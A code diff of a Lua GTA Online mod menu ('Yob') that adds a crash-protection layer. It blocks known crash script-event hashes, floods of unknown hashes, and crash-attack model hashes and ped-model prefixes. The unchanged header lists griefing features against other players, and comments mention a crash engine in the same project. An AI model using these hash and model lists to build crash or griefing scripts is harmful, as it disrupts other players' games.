@@ -13,13 +13,16 @@
           悬赏玩家 / 取消被动模式 / 去送披萨 / 头顶2B牌 / 无法瞄准我 / 震巨大噪音
           右上角「观看」开关：原生观战跟随所选目标玩家
           （崩溃页右上角同样有「观看」开关）
-    防护：
-      事件防护：拦截恶意脚本事件、非法参数与事件洪泛
-      同步防护：校验同步节点异常字段、附着风暴与创建洪泛
+    防护（已集成原「玩家」页：防护状态 + 玩家来源与隔离 + 拦截日志 + 防护开关）：
+      事件防护：拦截恶意脚本事件、异常参数与未知哈希洪泛（正常游玩不误拦）
+      同步防护：拦截异常挂载、附着本机角色/载具与 NaN 同步数据
+      崩溃防护：对照实际崩溃脚本，阻断崩溃事件、崩溃模型与实体洪泛
       特效防护：清理附近的爆炸粒子、贴花、火焰与投掷物
-      实体防护：清理挂载/越界/超速/异常模型实体与载具/NPC/物体风暴
-      自身防护：本地位置或速度异常时自动回滚安全坐标 / 清零速度
+      实体防护：只清理其他玩家拥有的附着/风暴实体，不动自己生成的载具与道具
+      自身防护：本地位置或速度异常时自动回滚、解除异常附着
       碰撞防护：阻断与异常坐标实体、隔离玩家实体的物理碰撞
+      玩家来源：在线玩家与威胁记录列表，可一键隔离/解除并查看拦截日志
+    防护全程静默运行，不弹窗、不输出日志
 
   对外接口：
       Yob.IsAuthorized() / Require() / OpenMenu() / CloseMenu() / ToggleMenu()
@@ -33,7 +36,7 @@ if type(_G.Yob) == "table" and _G.Yob._loaded then
     return
 end
 
-local YOB_VERSION = "1.45.0"
+local YOB_VERSION = "1.51.0"
 
 ------------------------------------------------------------------ 日志
 local function log(msg)
@@ -63,14 +66,15 @@ local disableAllFeatures
 -- 8. 防护核心（事件拦截 + 同步校验 + 场景清理 + 自身回滚 + 碰撞阻断）
 --==========================================================================
 local FeatureState = {
-    event = true, sync = true, fx = true, entity = true, self = true, collide = true,
+    event = true, sync = true, crash = true, fx = true, entity = true, self = true, collide = true,
 }
-local FeatureOrder = { "event", "sync", "fx", "entity", "self", "collide" }
+local FeatureOrder = { "event", "sync", "crash", "fx", "entity", "self", "collide" }
 local FEATURE_DEFS = {
     event   = { label = "事件防护", desc = "拦截恶意脚本事件与洪泛" },
-    sync    = { label = "同步防护", desc = "校验同步节点与创建洪泛" },
+    sync    = { label = "同步防护", desc = "拦截异常附着与同步数据" },
+    crash   = { label = "崩溃防护", desc = "拦截崩溃事件、模型与洪泛" },
     fx      = { label = "特效防护", desc = "清理爆炸粒子与投掷物" },
-    entity  = { label = "实体防护", desc = "清理挂载/越界/超速实体" },
+    entity  = { label = "实体防护", desc = "只清理外来的附着/风暴实体" },
     self    = { label = "自身防护", desc = "位置速度异常自动回滚" },
     collide = { label = "碰撞防护", desc = "阻断异常实体的物理碰撞" },
 }
@@ -175,7 +179,6 @@ do
             blockedNames[pid] = nm
             ensurePlayerRecord(pid, nm)
             addProtectLog("隔离", "手动隔离 " .. nm .. " (ID " .. tostring(pid) .. ")")
-            toast("已隔离玩家 " .. nm, 2000)
         else
             local nm = blockedNames[pid] or tostring(pid)
             blockedPlayers[pid] = nil
@@ -183,7 +186,6 @@ do
             local rec = ProtectPlayers[pid]
             if rec then rec.untilMs = 0 end
             addProtectLog("解除", "解除隔离 " .. nm)
-            toast("已解除隔离", 1800)
         end
         return true
     end
@@ -219,9 +221,6 @@ do
     end
 
     ensureNatives()
-    if not nativesReady then
-        log("Native 表未加载，防护功能暂不可用")
-    end
 
     local function getContext()
         local pid, ped, veh = -1, 0, 0
@@ -359,18 +358,46 @@ do
 
     ------------------------------------------------------------------ 事件防护
     local function u32(v) return v % 4294967296 end
+    -- 已知会直接导致客户端崩溃/黑屏的脚本事件哈希（由「崩溃防护」开关控制）
     local CRASH_EVENT_HASHES = {
-        [u32(0x8638A0AB)] = true,
-        [u32(0xB04B48E7)] = true,
+        [u32(0x8638A0AB)] = true, -- 崩溃枪 / 冻结
+        [u32(0xB04B48E7)] = true, -- 黑屏冻结
     }
     local EVENT_RATE_WINDOW = 1000
-    local EVENT_RATE_LIMIT = 16
-    local EVENT_QUARANTINE_MS = 4000
-    local EVENT_ARG_MAX = 20
-    local EVENT_STRING_MAX = 160
+    local EVENT_BURST_LIMIT = 96    -- 1 秒内超过该数量才视为异常洪泛（正常游玩远低于此值）
+    local EVENT_HARD_FLOOD = 400    -- 1 秒内超过该数量才视为恶意洪泛并短时隔离
+    local EVENT_QUARANTINE_MS = 1500
+    local EVENT_ARG_MAX = 96
+    local EVENT_STRING_MAX = 300
     local eventBuckets = {}
     local eventQuarantine = {}
-    local lastSElogMs = 0
+    local UNKNOWN_EVENT_BURST = 8   -- 未知事件哈希 1 秒内超过该数量才判定为随机哈希洪泛（鲨鱼风暴等一次发 8 个随机哈希）
+    local eventUnknownBuckets = {}
+    local eventNameKnown = {}       -- GetScriptEventName 缓存：true=已注册 / false=未知
+    local eventNameCacheCount = 0
+
+    -- 用 GTA.GetScriptEventName 判断事件哈希是否已注册；API 不可用或调用异常时按“已注册”处理，绝不误伤
+    local function eventHashRegistered(norm)
+        local cached = eventNameKnown[norm]
+        if cached ~= nil then return cached end
+        if type(GTA) ~= "table" or type(GTA.GetScriptEventName) ~= "function" then return true end
+        local signed = norm >= 2147483648 and (norm - 4294967296) or norm
+        local ok, success, name = pcall(function() return GTA.GetScriptEventName(signed) end)
+        if not ok then return true end
+        local registered = true
+        if success == false then
+            registered = false
+        elseif success == true then
+            registered = not (name == nil or name == "" or name == "**Invalid**")
+        end
+        if eventNameCacheCount > 1024 then
+            eventNameKnown = {}
+            eventNameCacheCount = 0
+        end
+        eventNameKnown[norm] = registered
+        eventNameCacheCount = eventNameCacheCount + 1
+        return registered
+    end
 
     local function formatEventHash(h)
         local n = tonumber(h)
@@ -387,7 +414,9 @@ do
     end
 
     local function handleScriptedGameEvent(sender, args)
-        if not isProtected("event") then return false end
+        local evOn = isProtected("event")
+        local crashOn = isProtected("crash")
+        if not evOn and not crashOn then return false end
         if type(args) ~= "table" then return false end
 
         local sid = -1
@@ -398,77 +427,86 @@ do
 
         local now = protectNowMs()
         local hash = args[1]
-        local suspicious, reason = false, nil
+        local hashValid = type(hash) == "number" and hash == hash
+            and hash ~= math.huge and hash ~= -math.huge and hash % 1 == 0
+        local knownCrash = false
         local hashText = "?"
+        local normHash = nil
+        if hashValid then
+            normHash = hash % 4294967296
+            hashText = formatEventHash(normHash)
+            knownCrash = CRASH_EVENT_HASHES[normHash] == true
+        end
 
-        if type(hash) == "number" and hash == hash
-            and hash ~= math.huge and hash ~= -math.huge then
-            if hash % 1 ~= 0 then
-                suspicious, reason = true, "非法事件哈希"
+        local suspicious, reason = false, nil
+        if knownCrash then
+            if crashOn then suspicious, reason = true, "恶意崩溃事件" end
+        elseif not hashValid then
+            if evOn then suspicious, reason = true, "非法事件哈希" end
+        elseif evOn then
+            -- 参数校验只拦明显异常：超多参数 / 超长字符串 / NaN / Inf，正常事件一律放行
+            local argc = #args
+            if argc > EVENT_ARG_MAX then
+                suspicious, reason = true, "参数数量异常"
             else
-                local norm = hash % 4294967296
-                hashText = formatEventHash(norm)
-                if CRASH_EVENT_HASHES[norm] then
-                    suspicious, reason = true, "已知恶意事件"
-                end
-            end
-        else
-            suspicious, reason = true, "非法事件哈希"
-        end
-
-        local argc = #args
-        if argc < 2 or argc > EVENT_ARG_MAX then
-            suspicious = true
-            reason = reason or "参数数量异常"
-        end
-        if not suspicious then
-            for i = 2, argc do
-                local v = args[i]
-                local tv = type(v)
-                if tv == "number" then
-                    if v ~= v or v == math.huge or v == -math.huge then
-                        suspicious, reason = true, "参数数值异常"
-                        break
-                    end
-                elseif tv == "string" then
-                    if #v > EVENT_STRING_MAX then
+                for i = 2, argc do
+                    local v = args[i]
+                    local tv = type(v)
+                    if tv == "number" then
+                        if v ~= v or v == math.huge or v == -math.huge then
+                            suspicious, reason = true, "参数数值异常"
+                            break
+                        end
+                    elseif tv == "string" and #v > EVENT_STRING_MAX then
                         suspicious, reason = true, "参数长度异常"
                         break
                     end
-                elseif tv ~= "boolean" and tv ~= "nil" then
-                    suspicious, reason = true, "参数类型异常"
-                    break
                 end
             end
         end
 
-        if blockedPlayers[sid] then
-            suspicious = true
-            reason = reason or "手动隔离"
+        -- 未知事件哈希洪泛：随机哈希崩溃脚本连续发送未知哈希时才拦截（单个未知事件照常放行）
+        if crashOn and not suspicious and not knownCrash and normHash ~= nil
+            and not eventHashRegistered(normHash) then
+            local ub = eventUnknownBuckets[sid]
+            if not ub or now - ub.t >= EVENT_RATE_WINDOW then
+                ub = { t = now, n = 0 }
+                eventUnknownBuckets[sid] = ub
+            end
+            ub.n = ub.n + 1
+            if ub.n > UNKNOWN_EVENT_BURST then
+                suspicious, reason = true, "未知事件洪泛"
+            end
         end
 
-        local q = eventQuarantine[sid]
-        if q and now < q then
-            suspicious = true
-            reason = reason or "洪泛隔离中"
-        elseif q then
-            eventQuarantine[sid] = nil
+        if evOn and not suspicious and blockedPlayers[sid] then
+            suspicious, reason = true, "手动隔离"
         end
 
-        local rec = eventBuckets[sid]
-        if not rec or now - rec.t >= EVENT_RATE_WINDOW then
-            rec = { t = now, n = 0 }
-            eventBuckets[sid] = rec
-        end
-        rec.n = rec.n + 1
-        if rec.n > EVENT_RATE_LIMIT then
-            suspicious = true
-            reason = reason or "事件洪泛"
-            if not eventQuarantine[sid] or now >= eventQuarantine[sid] then
+        -- 速率限制：容忍正常突发，仅极端洪泛才拦截并短时隔离
+        if evOn then
+            local q = eventQuarantine[sid]
+            if q then
+                if now < q then
+                    if not suspicious then suspicious, reason = true, "洪泛隔离中" end
+                else
+                    eventQuarantine[sid] = nil
+                end
+            end
+            local rec = eventBuckets[sid]
+            if not rec or now - rec.t >= EVENT_RATE_WINDOW then
+                rec = { t = now, n = 0 }
+                eventBuckets[sid] = rec
+            end
+            rec.n = rec.n + 1
+            if rec.n > EVENT_HARD_FLOOD and (not eventQuarantine[sid] or now >= eventQuarantine[sid]) then
                 eventQuarantine[sid] = now + EVENT_QUARANTINE_MS
                 ProtectStats.quarantined = ProtectStats.quarantined + 1
                 local qrec = ensurePlayerRecord(sid, nil)
                 if qrec then qrec.untilMs = eventQuarantine[sid] end
+            end
+            if rec.n > EVENT_BURST_LIMIT and not suspicious then
+                suspicious, reason = true, "事件洪泛"
             end
         end
 
@@ -483,225 +521,139 @@ do
             ProtectStats.blockedSE = ProtectStats.blockedSE + 1
             ProtectStats.lastEventText = "脚本事件 " .. hashText .. " · 玩家 " .. tostring(sid)
             addProtectLog("事件", "拦截 " .. hashText .. " · " .. tostring(nm) .. " · " .. tostring(reason or ""))
-            if now - lastSElogMs >= 1500 then
-                lastSElogMs = now
-                log("已拦截脚本事件 " .. hashText .. " · 玩家 " .. tostring(sid) .. " · " .. tostring(reason or ""))
-            end
             return true
         end
         return false
     end
 
-    ------------------------------------------------------------------ 同步防护
-    local lastSynclogMs = 0
-    local SYNC_CREATE_WINDOW = 2000
-    local SYNC_CREATE_LIMIT = 40
-    local SYNC_ATTACH_MAX = 8
+    ------------------------------------------------------------------ 同步防护 / 崩溃防护（同步数据）
+    local SYNC_CREATE_WINDOW = 3000
+    local CRASH_CREATE_LIMIT = 48    -- 单玩家 3 秒内创建网络实体超过该数量：碎片/货机/载具环/对象池等崩溃脚本都会一波刷几十上百个
+    local SYNC_ATTACH_MAX = 8        -- 单次同步更新里附着节点数量上限
     local syncCreateBuckets = {}
-    local syncNodeMap = nil
-    local syncNodeEnumRef = nil
+    local nodeTypeNames = nil        -- eSyncDataNode 枚举值 -> 节点名（全量，用于通用数值扫描）
+    local nodeTypeEnumRef = nil
+
+    -- 崩溃脚本实际使用的专用模型（对照本文件夹 ECHO / KING / Yob 崩溃引擎）
+    -- 同步树崩溃：根模型 1352295901 循环挂载 24 个子模型；碎片崩溃：prop_fragtest_cnst_04
+    local CRASH_ATTACK_MODELS = {}
+    do
+        local treeModels = {
+            1352295901,
+            849958566, -568220328, 2155335200, 1272323782, 1296557055, 29828513, 2250084685, 2349112599,
+            1599985244, 3523942264, 3457195100, 3762929870, 1016189997, 861098586, 3613262246, 3245733464,
+            2494305715, 671173206, 3769155529, 978689073, 100436592, 3107991431, 1327834842, 1239708330,
+        }
+        for i = 1, #treeModels do CRASH_ATTACK_MODELS[u32(treeModels[i])] = true end
+        CRASH_ATTACK_MODELS[u32(310817095)] = true
+    end
+
+    -- 崩溃脚本用来替换/刷出的非法、过场、动物 Ped 模型前缀（mp_m_ / mp_f_ 是正常玩家模型，不能封）
+    local CRASH_MODEL_PREFIXES = { "slod_", "player_", "ig_", "cs_", "csb_", "a_c_" }
+    local crashModelBadCache = {}
+
+    local function crashModelBad(mh)
+        if type(mh) ~= "number" or mh == 0 or mh ~= mh or mh == math.huge or mh == -math.huge then
+            return false
+        end
+        local cached = crashModelBadCache[mh]
+        if cached ~= nil then return cached end
+        local bad = false
+        pcall(function()
+            local name = GTA.GetModelNameFromHash(mh)
+            if type(name) == "string" and name ~= "" then
+                local lower = name:lower()
+                for i = 1, #CRASH_MODEL_PREFIXES do
+                    local p = CRASH_MODEL_PREFIXES[i]
+                    if lower:sub(1, #p) == p then
+                        bad = true
+                        break
+                    end
+                end
+            end
+        end)
+        if #crashModelBadCache > 2048 then crashModelBadCache = {} end
+        crashModelBadCache[mh] = bad
+        return bad
+    end
 
     local function sectorBad(n)
         return numAnomaly(n.sectorPosX, 1e6) or numAnomaly(n.sectorPosY, 1e6) or numAnomaly(n.sectorPosZ, 1e6)
             or numAnomaly(n.SectorPosX, 1e6) or numAnomaly(n.SectorPosY, 1e6) or numAnomaly(n.SectorPosZ, 1e6)
+            or numAnomaly(n.sectorX, 1e6) or numAnomaly(n.sectorY, 1e6) or numAnomaly(n.sectorZ, 1e6)
             or vecAnomaly(n.LocalOffset, 1e6)
     end
 
-    -- 各同步节点异常字段校验（字段不存在或类型不符时直接跳过，避免误伤正常同步）
+    -- 附着校验：崩溃脚本把实体/道具/车辆挂到目标身上（无效Ped、屌爆、拖车等），attachedObjectID 等于本机角色/载具网络 ID 时直接拦截
+    local function attachCheck(n, st)
+        if n.attached == true then
+            st.attachCount = st.attachCount + 1
+            local target = n.attachedObjectID
+            if type(target) == "number" and target > 0 then
+                if st.pedNet > 0 and target == st.pedNet then return "实体附着本机角色" end
+                if st.vehNet > 0 and target == st.vehNet then return "实体附着本机载具" end
+            end
+        end
+    end
+
+    -- 同步防护：只做高置信度校验（异常挂载 / 挂到本机角色或载具 / 区段坐标 NaN 或越界），正常同步数值不再按字段猜阈值
     local SYNC_NODE_CHECKS = {
         CPedGameStateDataNode = function(n)
             if n.onMount == true then return "异常同步挂载" end
         end,
-        CPedAttachDataNode = function(n, st)
-            if n.attached == true then
-                st.attachCount = st.attachCount + 1
-                local bone = n.attachBone
-                if type(bone) == "number" and (numAnomaly(bone, 256) or bone < 0) then
-                    return "异常附着骨骼"
-                end
-                if vecAnomaly(n.attachOffset, 1e5) or vecAnomaly(n.attachQuat, 1e4) then
-                    return "异常附着偏移"
-                end
-                if numAnomaly(n.attachHeading, 1e6) or numAnomaly(n.attachHeadingLimit, 1e6) then
-                    return "异常附着参数"
-                end
-            end
-        end,
-        CPhysicalAttachDataNode = function(n, st)
-            if n.attached == true then
-                st.attachCount = st.attachCount + 1
-                local b1, b2 = n.attachmentMyBone, n.attachmentOtherBone
-                if type(b1) == "number" and (numAnomaly(b1, 256) or b1 < -1) then return "异常附着骨骼" end
-                if type(b2) == "number" and (numAnomaly(b2, 256) or b2 < -1) then return "异常附着骨骼" end
-                if vecAnomaly(n.attachmentOffset, 1e5) or vecAnomaly(n.attachmentParentOffset, 1e5)
-                    or vecAnomaly(n.attachmentQuat, 1e4) then
-                    return "异常附着偏移"
-                end
-                if numAnomaly(n.InvMassScaleA, 1e5) or numAnomaly(n.InvMassScaleB, 1e5) then
-                    return "异常附着参数"
-                end
-            end
-        end,
-        CPedMovementDataNode = function(n)
-            if numAnomaly(n.DesiredMoveBlendRatioX, 1e5) or numAnomaly(n.DesiredMoveBlendRatioY, 1e5)
-                or numAnomaly(n.DesiredPitch, 1e5) or numAnomaly(n.MaxMoveBlendRatio, 1e5) then
-                return "异常移动数据"
-            end
-        end,
-        CPedOrientationDataNode = function(n)
-            if numAnomaly(n.currentHeading, 1e6) or numAnomaly(n.desiredHeading, 1e6) then
-                return "异常朝向数据"
-            end
-        end,
-        CPedCreationDataNode = function(n)
-            local mh = n.modelHash
-            if type(mh) == "number" and numAnomaly(mh, 4294967296) then
-                return "非法模型哈希"
-            end
-            if numAnomaly(n.maxHealth, 1e7) or (type(n.maxHealth) == "number" and n.maxHealth < -1) then
-                return "异常生命上限"
-            end
-            local seat = n.seat
-            if type(seat) == "number" and (numAnomaly(seat, 256) or seat < -1) then
-                return "异常座位数据"
-            end
-        end,
-        CPedInventoryDataNode = function(n)
-            if numAnomaly(n.numItems, 1024) or numAnomaly(n.numAmmos, 1024) then
-                return "异常背包数据"
-            end
-            if type(n.numItems) == "number" and n.numItems < 0 then return "异常背包数据" end
-            if type(n.numAmmos) == "number" and n.numAmmos < 0 then return "异常背包数据" end
-        end,
-        CPlayerAppearanceDataNode = function(n)
-            local mh = n.NewModelHash
-            if type(mh) == "number" and numAnomaly(mh, 4294967296) then
-                return "异常玩家模型"
-            end
-        end,
-        CPlayerCreationDataNode = function(n)
-            local mh = n.ModelHash
-            if type(mh) == "number" and numAnomaly(mh, 4294967296) then
-                return "异常玩家模型"
-            end
-        end,
-        CPlayerGameStateDataNode = function(n)
-            if numAnomaly(n.MaxHealth, 1e8) or numAnomaly(n.MaxArmour, 1e8) then
-                return "异常玩家状态数据"
-            end
-            if type(n.MaxHealth) == "number" and n.MaxHealth < -1 then return "异常玩家状态数据" end
-            if type(n.MaxArmour) == "number" and n.MaxArmour < -1 then return "异常玩家状态数据" end
-            if vecAnomaly(n.vVoiceProximityOverride, 1e5)
-                or vecAnomaly(n.vExtendedPopulationRangeCenter, 1e6)
-                or vecAnomaly(n.ScriptedWeaponFirePos, 1e6) then
-                return "异常玩家状态数据"
-            end
-            if numAnomaly(n.WeaponDamageModifier, 1e5) or numAnomaly(n.WeaponDefenseModifier, 1e5)
-                or numAnomaly(n.MeleeDamageModifier, 1e5) or numAnomaly(n.MeleeUnarmedDamageModifier, 1e5)
-                or numAnomaly(n.WeaponMinigunDefenseModifier, 1e5) or numAnomaly(n.VehicleShareMultiplier, 1e5)
-                or numAnomaly(n.sizeOfNetArrayData, 1e8) then
-                return "异常玩家状态数据"
-            end
-        end,
-        CPlayerCameraDataNode = function(n)
-            if vecAnomaly(n.Position, 1e6) or vecAnomaly(n.LookAtPosition, 1e6)
-                or vecAnomaly(n.lockOnTargetOffset, 1e6) or vecAnomaly(n.playerToTargetAimOffset, 1e6)
-                or numAnomaly(n.eulersX, 1e6) or numAnomaly(n.eulersZ, 1e6) then
-                return "异常镜头数据"
-            end
-        end,
-        CPedSectorPosNode = function(n)
-            if sectorBad(n) then return "异常区段坐标" end
-        end,
-        CSectorPositionDataNode = function(n)
-            if sectorBad(n) then return "异常区段坐标" end
-        end,
-        CObjectSectorPosNode = function(n)
-            if sectorBad(n) then return "异常区段坐标" end
-        end,
-        CPickupSectorPosNode = function(n)
-            if sectorBad(n) then return "异常区段坐标" end
-        end,
-        CSectorDataNode = function(n)
-            if numAnomaly(n.sectorX, 1e6) or numAnomaly(n.sectorY, 1e6) or numAnomaly(n.sectorZ, 1e6) then
-                return "异常区段数据"
-            end
-        end,
-        CVehicleHealthDataNode = function(n)
-            if numAnomaly(n.health, 1e8) or numAnomaly(n.bodyhealth, 1e8)
-                or numAnomaly(n.packedEngineHealth, 4294967296) or numAnomaly(n.packedPetrolTankHealth, 4294967296)
-                or arrayAnomaly(n.suspensionHealth, 1e8) then
-                return "异常载具生命数据"
-            end
-        end,
-        CVehicleControlDataNode = function(n)
-            if numAnomaly(n.throttle, 1e5) or numAnomaly(n.brakePedal, 1e5)
-                or numAnomaly(n.StickY, 1e5) or numAnomaly(n.SubCarDive, 1e5)
-                or numAnomaly(n.SubCarPitch, 1e5) or numAnomaly(n.subCarYaw, 1e5)
-                or numAnomaly(n.TargetGravityScale, 1e5) or numAnomaly(n.topSpeedPercent, 1e5)
-                or numAnomaly(n.BVTHStoppingDist, 1e5) or numAnomaly(n.numWheels, 64) then
-                return "异常载具控制数据"
-            end
-            if type(n.numWheels) == "number" and n.numWheels < -1 then return "异常载具控制数据" end
-        end,
-        CHeliControlDataNode = function(n)
-            if numAnomaly(n.throttle, 1e5) or numAnomaly(n.pitchControl, 1e5)
-                or numAnomaly(n.rollControl, 1e5) or numAnomaly(n.throttleControl, 1e5)
-                or numAnomaly(n.yawControl, 1e5) or numAnomaly(n.jetPackThrusterThrottle, 1e5)
-                or numAnomaly(n.jetPackStrafeForceScale, 1e5) or numAnomaly(n.TargetGravityScale, 1e5)
-                or numAnomaly(n.topSpeedPercent, 1e5) or numAnomaly(n.BVTHStoppingDist, 1e5)
-                or numAnomaly(n.landingGearState, 1e5) or numAnomaly(n.numWheels, 64) then
-                return "异常直升机控制数据"
-            end
-            if type(n.numWheels) == "number" and n.numWheels < -1 then return "异常直升机控制数据" end
-        end,
-        CVehicleGameStateDataNode = function(n)
-            if numAnomaly(n.HeadlightMultiplier, 1e5) or numAnomaly(n.downforceModifierFront, 1e5)
-                or numAnomaly(n.downforceModifierRear, 1e5)
-                or numAnomaly(n.customPathNodeStreamingRadius, 1e6) then
-                return "异常载具状态数据"
-            end
-        end,
-        CPlaneGameStateDataNode = function(n)
-            if numAnomaly(n.EngineDamageScale, 1e6) or numAnomaly(n.LODdistance, 1e6)
-                or arrayAnomaly(n.SectionDamage, 1e6) or arrayAnomaly(n.SectionDamageScale, 1e6)
-                or arrayAnomaly(n.LandingGearSectionDamageScale, 1e6) then
-                return "异常飞机状态数据"
-            end
-        end,
-        CPhysicalGameStateDataNode = function(n)
-            if numAnomaly(n.customFadeDuration, 1e7) then return "异常实体状态数据" end
-            if type(n.customFadeDuration) == "number" and n.customFadeDuration < -1 then
-                return "异常实体状态数据"
-            end
-        end,
-        CVehicleTaskDataNode = function(n)
-            if numAnomaly(n.taskDataSize, 1e6) or numAnomaly(n.taskType, 4294967296)
-                or arrayAnomaly(n.taskData, math.huge) then
-                return "异常载具任务数据"
-            end
-            if type(n.taskDataSize) == "number" and n.taskDataSize < 0 then
-                return "异常载具任务数据"
-            end
-        end,
-        CVehicleProximityMigrationDataNode = function(n)
-            if vecAnomaly(n.position, 1e6) or numAnomaly(n.maxOccupants, 64) then
-                return "异常迁移数据"
-            end
-            if type(n.maxOccupants) == "number" and n.maxOccupants < -1 then
-                return "异常迁移数据"
-            end
-        end,
-        CObjectCreationDataNode = function(n)
-            if vecAnomaly(n.objectPosition, 1e6) or vecAnomaly(n.ScriptGrabPosition, 1e6)
-                or numAnomaly(n.ScriptGrabRadius, 1e5) then
-                return "异常物体创建数据"
-            end
+        CPedAttachDataNode = attachCheck,
+        CPhysicalAttachDataNode = attachCheck,
+        CSectorPositionDataNode = function(n) if sectorBad(n) then return "异常区段坐标" end end,
+        CPedSectorPosNavMeshNode = function(n) if sectorBad(n) then return "异常区段坐标" end end,
+        CPlayerSectorPosNode = function(n) if sectorBad(n) then return "异常区段坐标" end end,
+        CObjectSectorPosNode = function(n) if sectorBad(n) then return "异常区段坐标" end end,
+        CPickupSectorPosNode = function(n) if sectorBad(n) then return "异常区段坐标" end end,
+        CSectorDataNode = function(n) if sectorBad(n) then return "异常区段坐标" end end,
+        CPedSectorPosMapNode = function(n)
+            if vecAnomaly(n.LocalOffset, 1e6) then return "异常区段坐标" end
         end,
     }
 
+    -- 崩溃防护：崩溃 Ped / 玩家模型（slod_*、player_zero/one/two、过场 cs_/ig_、动物 a_c_*）
+    local CRASH_NODE_CHECKS = {
+        CPedCreationDataNode = function(n)
+            if crashModelBad(n.modelHash) then return "非法崩溃模型" end
+        end,
+        CPlayerAppearanceDataNode = function(n)
+            if crashModelBad(n.NewModelHash) then return "非法崩溃模型" end
+        end,
+        CPlayerCreationDataNode = function(n)
+            if crashModelBad(n.ModelHash) then return "非法崩溃模型" end
+        end,
+    }
+
+    local function badNumber(v)
+        return v ~= v or v == math.huge or v == -math.huge
+    end
+
+    -- 正常同步数据里不会出现 NaN/Inf：对所有同步节点字段统一扫描（深度 2，带读取预算）
+    local function dataHasBadNumber(t, depth, budget)
+        if type(t) ~= "table" then return false end
+        for _, v in pairs(t) do
+            budget.n = budget.n - 1
+            if budget.n <= 0 then return false end
+            local tv = type(v)
+            if tv == "number" then
+                if badNumber(v) then return true end
+            elseif tv == "userdata" then
+                local x, y, z = nil, nil, nil
+                pcall(function() x, y, z = v.x, v.y, v.z end)
+                if type(x) == "number" and badNumber(x) then return true end
+                if type(y) == "number" and badNumber(y) then return true end
+                if type(z) == "number" and badNumber(z) then return true end
+            elseif tv == "table" and depth < 2 then
+                if dataHasBadNumber(v, depth + 1, budget) then return true end
+            end
+        end
+        return false
+    end
+
     local function blockSyncUpdate(ownerPid, reason)
-        local now = protectNowMs()
         local nm = resolvePlayerName(ownerPid, nil)
         local prec = ensurePlayerRecord(ownerPid, nm)
         if prec then
@@ -712,88 +664,123 @@ do
         ProtectStats.blockedSync = ProtectStats.blockedSync + 1
         ProtectStats.lastEventText = "同步" .. tostring(reason) .. " · 玩家 " .. tostring(ownerPid)
         addProtectLog("同步", "拦截" .. tostring(reason) .. " · " .. tostring(nm))
-        if now - lastSynclogMs >= 1500 then
-            lastSynclogMs = now
-            log("已拦截同步" .. tostring(reason) .. " · 玩家 " .. tostring(ownerPid))
-        end
         return false
     end
 
     local function handleCanApplyNodeData(isCreate, modelHash, position, netObject, updatedNodes)
-        if not isProtected("sync") then return true end
+        local syncOn = isProtected("sync")
+        local crashOn = isProtected("crash")
+        if not syncOn and not crashOn then return true end
         if type(updatedNodes) ~= "table" then return true end
 
         local ownerPid = -1
         if netObject ~= nil then pcall(function() ownerPid = netObject.PlayerId end) end
         local localPid = getContext()
         if type(ownerPid) == "number" and localPid >= 0 and ownerPid == localPid then
-            return true
-        end
-
-        -- 前置校验：非法模型哈希 / 异常坐标 / 隔离状态
-        if type(modelHash) == "number" and numAnomaly(modelHash, 4294967296) then
-            return blockSyncUpdate(ownerPid, "非法模型哈希")
-        end
-        local px, py, pz = nil, nil, nil
-        if position ~= nil then
-            pcall(function() px, py, pz = position.x, position.y, position.z end)
-        end
-        if type(px) == "number" and type(py) == "number" and type(pz) == "number"
-            and coordsInvalid(px, py, pz) then
-            return blockSyncUpdate(ownerPid, "异常同步坐标")
+            return true -- 本机创建的实体一律放行（自己的载具/道具不会被同步防护拦截）
         end
         if blockedPlayers[ownerPid] then
             return blockSyncUpdate(ownerPid, "手动隔离")
         end
 
-        -- 创建实体洪泛：单玩家短时间大量创建网络实体时拦截
-        local now = protectNowMs()
-        if isCreate then
+        -- 位置校验：NaN/Inf/越界坐标
+        if position ~= nil then
+            local px, py, pz = nil, nil, nil
+            pcall(function() px, py, pz = position.x, position.y, position.z end)
+            if type(px) == "number" and type(py) == "number" and type(pz) == "number"
+                and coordsInvalid(px, py, pz) then
+                return blockSyncUpdate(ownerPid, "异常同步坐标")
+            end
+        end
+
+        -- 创建类校验（崩溃防护）：崩溃专用模型 / 崩溃 Ped 模型 / 实体洪泛
+        if crashOn and isCreate == true then
+            if type(modelHash) == "number" then
+                if badNumber(modelHash) then
+                    return blockSyncUpdate(ownerPid, "非法模型哈希")
+                end
+                local mh = modelHash % 4294967296
+                if CRASH_ATTACK_MODELS[mh] then
+                    return blockSyncUpdate(ownerPid, "崩溃脚本模型")
+                end
+                if crashModelBad(mh) then
+                    return blockSyncUpdate(ownerPid, "非法崩溃模型")
+                end
+            end
+            local now = protectNowMs()
             local b = syncCreateBuckets[ownerPid]
             if not b or now - b.t >= SYNC_CREATE_WINDOW then
                 b = { t = now, n = 0 }
                 syncCreateBuckets[ownerPid] = b
             end
             b.n = b.n + 1
-            if b.n > SYNC_CREATE_LIMIT then
-                return blockSyncUpdate(ownerPid, "创建实体洪泛")
+            if b.n > CRASH_CREATE_LIMIT then
+                return blockSyncUpdate(ownerPid, "实体洪泛")
             end
         end
 
         local syncEnum = _G.eSyncDataNode
         if type(syncEnum) ~= "table" then return true end
-        if not syncNodeMap or syncNodeEnumRef ~= syncEnum then
-            syncNodeMap = {}
-            for name in pairs(SYNC_NODE_CHECKS) do
-                if syncEnum[name] ~= nil then syncNodeMap[syncEnum[name]] = name end
+        if nodeTypeNames == nil or nodeTypeEnumRef ~= syncEnum then
+            nodeTypeNames = {}
+            for name, enumVal in pairs(syncEnum) do
+                if type(name) == "string" and enumVal ~= nil then
+                    nodeTypeNames[enumVal] = name
+                end
             end
-            syncNodeEnumRef = syncEnum
+            nodeTypeEnumRef = syncEnum
         end
-        local nmap = syncNodeMap
-        local state = { attachCount = 0 }
+        local nmap = nodeTypeNames
+
+        local state = { attachCount = 0, pedNet = 0, vehNet = 0 }
+        if syncOn then
+            local _, lped, lveh = getContext()
+            if type(lped) == "number" and lped ~= 0 then
+                pcall(function() state.pedNet = NETWORK.PED_TO_NET(lped) or 0 end)
+            end
+            if type(lveh) == "number" and lveh ~= 0 then
+                pcall(function() state.vehNet = NETWORK.VEH_TO_NET(lveh) or 0 end)
+            end
+        end
+
+        local budget = { n = 240 }
+        local scanned = 0
         for _, node in ipairs(updatedNodes) do
-            if node then
-                local name = nil
+            if node ~= nil and scanned < 32 and budget.n > 0 then
+                scanned = scanned + 1
+                local name, data = nil, nil
                 pcall(function()
                     local nt = node:GetNodeType()
                     name = nmap[nt]
+                    if name ~= nil then data = node:As(name) end
                 end)
-                if name then
-                    local okCheck, reason = pcall(function()
-                        local data = nil
